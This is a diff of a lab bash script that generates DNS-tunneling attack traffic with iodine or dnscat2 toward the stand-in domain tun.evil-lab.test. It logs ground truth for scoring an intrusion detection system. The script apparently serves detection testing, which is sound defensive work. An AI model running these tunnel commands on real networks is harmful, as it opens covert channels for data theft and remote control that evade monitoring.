@@ -1,14 +1,17 @@
 #!/usr/bin/env bash
-# Attack script: UC2 - DNS Tunneling (run on VM6 10.0.2.21)
-# Modes:
-#   sim (default): sends high-entropy, long-subdomain TXT/A DNS queries to tun.evil-lab.test via VM4_RESOLVER_IP (10.0.2.10)
-#   dnscat2: runs dnscat2 client if installed (requires dnscat server on VM1)
-#   iodine: runs iodine client if installed (requires iodined server on VM1)
-# Optional flag:
-#   --direct-dns: also sends direct UDP/53 queries to VM1_IP (10.0.0.10) bypassing VM4_RESOLVER_IP (triggers UC2 spec rule)
+# Attack script: UC2 - DNS Tunneling (chay tren VM6 10.0.2.21). Tool that: iodine hoac dnscat2.
+# Duong di: VM6 -> resolver VM4 (10.0.2.10) -> VM1 (server tunnel). Zeek LAN thay truy van
+# *.tun.evil-lab.test entropy cao qua resolver -> UC2 anomaly rule.
+#
+# CHUAN BI phia server (mot lan):
+#   VM1 : sudo bash lab/vm1-kali/install.sh configure   (dung iodined/dnscat2 server)
+#   VM4 : sudo bash lab/vm4-lan/install.sh configure     (dnsmasq forward zone tunnel ve VM1)
+#
+# Tuy chon --direct-dns: gui truy van thang VM1:53 (bo qua resolver) -> UC2 spec rule.
 #
 # Usage:
-#   bash attacks/uc2/run_uc2_dnstunnel.sh [--mode sim|dnscat2|iodine] [--count N] [--domain DOM] [--direct-dns] [--gt-file PATH]
+#   bash attacks/uc2/run_uc2_dnstunnel.sh [--mode iodine|dnscat2] [--domain DOM] \
+#       [--duration SEC] [--direct-dns] [--gt-file PATH]
 set -euo pipefail
 
 SCRIPT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
@@ -17,73 +20,56 @@ REPO_ROOT="$(cd "$SCRIPT_DIR/../.." && pwd)"
 source "$REPO_ROOT/lab/common.sh"
 load_env
 
-MODE="sim"
-COUNT=25
+MODE="iodine"
 TUN_DOMAIN="tun.evil-lab.test"
+DURATION=90
 DIRECT_DNS=0
+TUN_PASSWORD="${TUN_PASSWORD:-lab_tunnel_only}"
 GT_FILE="${GROUND_TRUTH_LOG:-/tmp/idps_ground_truth.jsonl}"
 
 while [[ $# -gt 0 ]]; do
   case "$1" in
-    --mode) MODE="${2:-sim}"; shift 2 ;;
-    --count) COUNT="${2:-25}"; shift 2 ;;
+    --mode) MODE="${2:-iodine}"; shift 2 ;;
     --domain) TUN_DOMAIN="${2:-tun.evil-lab.test}"; shift 2 ;;
+    --duration) DURATION="${2:-90}"; shift 2 ;;
     --direct-dns) DIRECT_DNS=1; shift ;;
     --gt-file) GT_FILE="${2:-$GT_FILE}"; shift 2 ;;
-    -h|--help)
-      echo "Usage: $0 [--mode sim|dnscat2|iodine] [--count N] [--domain DOM] [--direct-dns] [--gt-file PATH]"
-      exit 0 ;;
+    -h|--help) echo "Usage: $0 [--mode iodine|dnscat2] [--domain DOM] [--duration SEC] [--direct-dns] [--gt-file PATH]"; exit 0 ;;
     *) die "Unknown argument: $1" ;;
   esac
 done
 
-gen_high_entropy_label() {
-  # Generates a 52-char base32/alphanumeric high-entropy payload label
-  if command -v python3 >/dev/null 2>&1; then
-    python3 -c 'import os, base64; print(base64.b32encode(os.urandom(32)).decode().rstrip("=").lower()[:52])'
-  else
-    head -c 26 /dev/urandom | od -An -tx1 | tr -d ' \n'
-  fi
-}
-
 EPISODE_ID="ep-uc2-dnstunnel-${MODE}-$(date -u +%Y%m%dT%H%M%SZ)-$$"
 START_TIME="$(date -u +%Y-%m-%dT%H:%M:%SZ)"
-log "[UC2 DNS Tunnel] episode=$EPISODE_ID mode=$MODE domain=$TUN_DOMAIN resolver=$VM4_RESOLVER_IP count=$COUNT"
+log "[UC2 DNS Tunnel] episode=$EPISODE_ID mode=$MODE domain=$TUN_DOMAIN resolver=$VM4_RESOLVER_IP duration=${DURATION}s"
 
 case "$MODE" in
-  sim)
-    for ((i = 1; i <= COUNT; i++)); do
-      lbl1="$(gen_high_entropy_label)"
-      lbl2="$(gen_high_entropy_label | cut -c1-24)"
-      fqdn="${lbl1}.${lbl2}.${TUN_DOMAIN}"
-      qtype="TXT"
-      (( i % 5 == 0 )) && qtype="A"
-      dig +time=2 +tries=1 @"$VM4_RESOLVER_IP" "$fqdn" "$qtype" >/dev/null 2>&1 || true
-      sleep 0.2
-    done
+  iodine)
+    require_tool iodine "apt install iodine"
+    # -r: ep di qua resolver dequy VM4 (khong tu doan duong); -P: mat khau khop iodined tren VM1.
+    # Can root de tao interface dns0; timeout de dung sau DURATION du bat tay thanh cong hay khong.
+    [[ $EUID -eq 0 ]] || log "CANH BAO: iodine can root de tao tun interface; co the that bai neu khong sudo"
+    timeout "$DURATION" iodine -f -P "$TUN_PASSWORD" -r "$VM4_RESOLVER_IP" "$TUN_DOMAIN" || true
     ;;
   dnscat2)
-    command -v dnscat >/dev/null 2>&1 || die "dnscat not installed (use --mode sim)"
-    timeout 20 dnscat --dns "server=${VM4_RESOLVER_IP},port=53" "$TUN_DOMAIN" >/dev/null 2>&1 || true
+    # Kali: binary co the ten `dnscat2` hoac `dnscat`
+    BIN="$(command -v dnscat2 || command -v dnscat || true)"
+    [[ -n "$BIN" ]] || die "Thieu dnscat2/dnscat. Cai tu https://github.com/iagox86/dnscat2"
+    timeout "$DURATION" "$BIN" --dns "server=${VM4_RESOLVER_IP},domain=${TUN_DOMAIN}" --no-encryption || true
     ;;
-  iodine)
-    command -v iodine >/dev/null 2>&1 || die "iodine not installed (use --mode sim)"
-    timeout 20 iodine -f "$VM4_RESOLVER_IP" "dnscat.lab.test" >/dev/null 2>&1 || true
-    ;;
-  *)
-    die "Invalid mode: $MODE (use sim, dnscat2, or iodine)"
-    ;;
+  *) die "mode phai la iodine hoac dnscat2" ;;
 esac
 
 if [[ "$DIRECT_DNS" -eq 1 ]]; then
-  log "[UC2 Direct DNS Spec] querying external $VM1_IP:53 directly (bypassing $VM4_RESOLVER_IP)"
+  require_tool dig "apt install dnsutils"
+  log "[UC2 Direct DNS Spec] truy van thang $VM1_IP:53 (bo qua $VM4_RESOLVER_IP)"
   for ((i = 1; i <= 5; i++)); do
-    lbl="$(gen_high_entropy_label | cut -c1-32)"
+    lbl="$(head -c 24 /dev/urandom | od -An -tx1 | tr -d ' \n')"
     dig +time=1 +tries=1 @"$VM1_IP" "${lbl}.${TUN_DOMAIN}" TXT >/dev/null 2>&1 || true
   done
 fi
 
 END_TIME="$(date -u +%Y-%m-%dT%H:%M:%SZ)"
-printf '{"episode_id":"%s","uc":"uc2","start_time":"%s","end_time":"%s","src_host":"%s","dest_host":"%s","action":"uc2_dns_tunnel_%s_%s_queries"}\n' \
-  "$EPISODE_ID" "$START_TIME" "$END_TIME" "$VM6_IP" "$VM4_RESOLVER_IP" "$MODE" "$COUNT" >> "$GT_FILE"
+printf '{"episode_id":"%s","uc":"uc2","start_time":"%s","end_time":"%s","src_host":"%s","dest_host":"%s","action":"uc2_dns_tunnel_%s"}\n' \
+  "$EPISODE_ID" "$START_TIME" "$END_TIME" "$VM6_IP" "$VM4_RESOLVER_IP" "$MODE" >> "$GT_FILE"
 log "[UC2 DNS Tunnel] done; ground_truth appended to $GT_FILE"
